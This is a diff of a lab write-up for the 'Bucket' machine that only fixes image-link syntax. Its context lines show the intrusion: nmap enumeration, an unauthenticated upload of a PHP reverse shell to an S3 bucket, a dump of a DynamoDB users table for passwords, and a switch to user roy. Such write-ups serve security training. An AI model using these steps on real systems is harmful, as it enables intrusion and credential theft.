@@ -18,15 +18,15 @@
 ```bash
 nmap -sC -sV -p- -T4 <TARGET_IP> -oN nmap_bucket.txt
 ```
-[!nmap](/images/bucket/1.png)
+![!nmap](/images/bucket/1.png)
 * **Port 22 (SSH):** OpenSSH
 * **Port 80 (HTTP):** Apache HTTP Server (`bucket.htb`) hosting a static web application referencing `s3.bucket.htb`.
 
 * Added `bucket.htb` and `s3.bucket.htb` to `/etc/hosts`.
 
 Well looking at the source code of the website, there was the s3 bucket used to store the web content.
-[!web](/images/bucket/2.png)
-[!web-content](/images/bucket/3.png)
+![!web](/images/bucket/2.png)
+![!web-content](/images/bucket/3.png)
 
 ---
 
@@ -44,11 +44,11 @@ aws --endpoint-url=http://bucket.htb s3 ls
 aws --endpoint-url=http://bucket.htb s3 ls s3://adserver --recursive
 ```
 You could list items of the bucket. Moreover, you could download the files.
-[!bucket](/images/bucket/8.png)
+![!bucket](/images/bucket/8.png)
 Well , the next step of course to test the system if `putObject` is allowed and voila it is indeed allowed.
-[!buck](/images/bucket/6.png)
+![!buck](/images/bucket/6.png)
 * **Finding:** The `adserver` bucket mirrored the public web root of `bucket.htb` and allowed unauthenticated file uploads. Moreover, the apache server sits which serve the website, and php gets executed by the server.
-[!php-](/images/bucket/9.png)
+![!php-](/images/bucket/9.png)
 
 
 ### Step 2: Uploading a PHP Reverse Shell
@@ -63,20 +63,20 @@ aws --endpoint-url=http://bucket.htb s3 cp shell.php s3://adserver/shell.php
 # Trigger the shell before the scheduled S3 cleanup cronjob runs
 curl http://bucket.htb
 ```
-[!reverse-shell](/images/bucket/10.png)
+![!reverse-shell](/images/bucket/10.png)
 * **Result:** Obtained an interactive shell as `www-data`. Got the interactive shell using `script /dev/null -c bash`
 
 ---
 
 ## 4. Lateral Movement
 Got into the shell lets find out what we can do, listing the directories :- found out there is the directory perhaps may be project named `bucket-app` but `cd` command is denied.
-[!bucket-app](/images/bucket/11.png)
+![!bucket-app](/images/bucket/11.png)
 
 saw `+` symbol,  it is used for Access Control List (ACL) set. ACL's can be enumerated using getfacl utility.
-[!bucket-app1](/images/bucket/12.png)
+![!bucket-app1](/images/bucket/12.png)
 
 Ok, saw only `root` and `roy` have the permissions to this folder. Navigating to `/home/roy` there is the folder called project.
-[!project](/images/bucket/13.png)
+![!project](/images/bucket/13.png)
 Enumerating this found out `db.php` interesting then saw it's using DynamoDB. DynamoDB is a NoSQL database service that supports key-value and document data structures
 ```
 www-data@bucket:/home/roy/project$ cat /home/roy/project/db.php
@@ -105,7 +105,7 @@ aws --endpoint-url=http://bucket.htb dynamodb list-tables
 # Dump items from the 'users' table
 aws --endpoint-url=http://bucket.htb dynamodb scan --table-name users 
 ```
-[!user](/images/bucket/16.png)
+![!user](/images/bucket/16.png)
 
 Well, well found the passwords, tried all of them one of them worked out.
 * **Finding:** Extracted username and password pairs from the `users` table (`roy` / `[REDACTED_PASSWORD]`).
@@ -114,7 +114,7 @@ Well, well found the passwords, tried all of them one of them worked out.
 ```bash
 su - roy
 ```
-[!switch-user](/images/bucket/17.png)
+![!switch-user](/images/bucket/17.png)
 you can just switch the user to roy.
 * **Result:** Authenticated as system user `roy` and retrieved `user.txt`.
 
